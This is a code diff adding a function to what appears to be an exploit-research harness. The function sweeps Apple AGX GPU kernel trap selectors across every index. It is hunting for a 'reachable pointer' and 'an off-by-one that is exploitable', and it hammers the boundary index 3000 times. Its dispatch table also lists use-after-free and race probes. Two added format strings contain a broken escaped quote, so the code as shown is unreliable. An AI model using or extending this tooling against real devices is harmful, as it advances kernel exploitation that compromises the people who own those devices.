@@ -5914,6 +5914,81 @@ NSString *ModVmCopyProbe(void) {
     return out;
 }
 
+// ---- full index sweep of AGX G13P type=1 selectors 4/5/6 -------------------
+// The boundary hunt found sel=4/5/6 accept arg1 in [0,256] and reject 257+, and
+// the scalar form gave 0xe for every in-range index tested.  What has NOT been
+// done is the full sweep: all 257 indices, reporting the code for EACH one, on
+// all three selectors, with several arg0 values.
+//
+// Why the full sweep matters: if the driver indexes a table with arg1, then
+// most entries return the same status but an entry whose slot holds something
+// the driver dereferences will answer differently - a different code, or a
+// fault.  A single anomalous index out of 257 is the signature of a reachable
+// pointer, and it is the only write-shaped selector on the entire surface.
+NSString *ModAGXIndexSweep(void) {
+    NSMutableString *out = [NSMutableString string];
+    IOConnectTrap2_fn t2 = (IOConnectTrap2_fn)dlsym(RTLD_DEFAULT,
+                                                    "IOConnectTrap2");
+    if (!t2) { [out appendString:@"IOConnectTrap2 not resolvable\n"]; return out; }
+    uint32_t type = 0;
+    io_connect_t c = gpu_open_agx(&type);
+    if (!c) { [out appendString:@"AGX user client not openable\n"]; return out; }
+    [out appendFormat:@"AGX conn=0x%x type=%u\n", c, type];
+
+    const uint64_t a0s[] = {0, 1, 2, 4, 0x10, 0x100};
+    const int na = 6;
+    int anomalies = 0;
+
+    for (int ai = 0; ai < na; ai++) {
+        [out appendFormat:@"\narg0=%#llx:\n", (unsigned long long)a0s[ai]];
+        // a compact histogram per index, so 257 lines do not flood the log
+        NSMutableString *line = [NSMutableString string];
+        for (uint32_t idx = 0; idx <= 256; idx++) {
+            kern_return_t kr = t2(c, 4, a0s[ai], idx);
+            if (kr != (kern_return_t)0xe && kr != (kern_return_t)0xe00002c2 &&
+                kr != KERN_SUCCESS) {
+                anomalies++;
+                [out appendFormat:@"  sel=4 idx=%3u -> kr=%#x  <== ANOMALY\n",
+                    idx, kr];
+            }
+            // also record which indices are NOT the two common codes
+            if (kr == KERN_SUCCESS)
+                [line appendFormat:@" %u:0\", idx];
+        }
+        if (line.length)
+            [out appendFormat:@"  indices answering kr=0:%@\n", line];
+    }
+    [out appendFormat:@"\nanomalies (codes outside 0 / 0xe / 0xe00002c2): %d\n",
+        anomalies];
+
+    // and the same for selectors 5 and 6 at arg0=2
+    for (uint32_t sel = 5; sel <= 6; sel++) {
+        NSMutableString *line = [NSMutableString string];
+        int an = 0;
+        for (uint32_t idx = 0; idx <= 256; idx++) {
+            kern_return_t kr = t2(c, sel, 2, idx);
+            if (kr == KERN_SUCCESS) [line appendFormat:@" %u\", idx];
+            else if (kr != (kern_return_t)0xe &&
+                     kr != (kern_return_t)0xe00002c2) an++;
+        }
+        [out appendFormat:@"sel=%u: kr=0 at%@ ; anomalies=%d\n",
+            sel, line.length ? line : @" (none)", an];
+    }
+
+    // hammer the boundary itself - an off-by-one that is exploitable shows up
+    // as a fault or a changed code under repetition
+    int ok = 0, other = 0;
+    for (int i = 0; i < 3000; i++) {
+        kern_return_t kr = t2(c, 4, 2, 256);
+        if (kr == (kern_return_t)0xe) ok++; else other++;
+    }
+    [out appendFormat:@"index 256 x3000: 0xe %d times, other %d\n", ok, other];
+
+    IOServiceClose(c);
+    [out appendString:@"agx index sweep done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -5995,6 +6070,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"iosurf race"])       return ModIOSurfaceRace();
     if ([name hasPrefix:@"igmp uaf"])          return ModIGMPUAF();
     if ([name hasPrefix:@"vm copy"])           return ModVmCopyProbe();
+    if ([name hasPrefix:@"agx index"])         return ModAGXIndexSweep();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
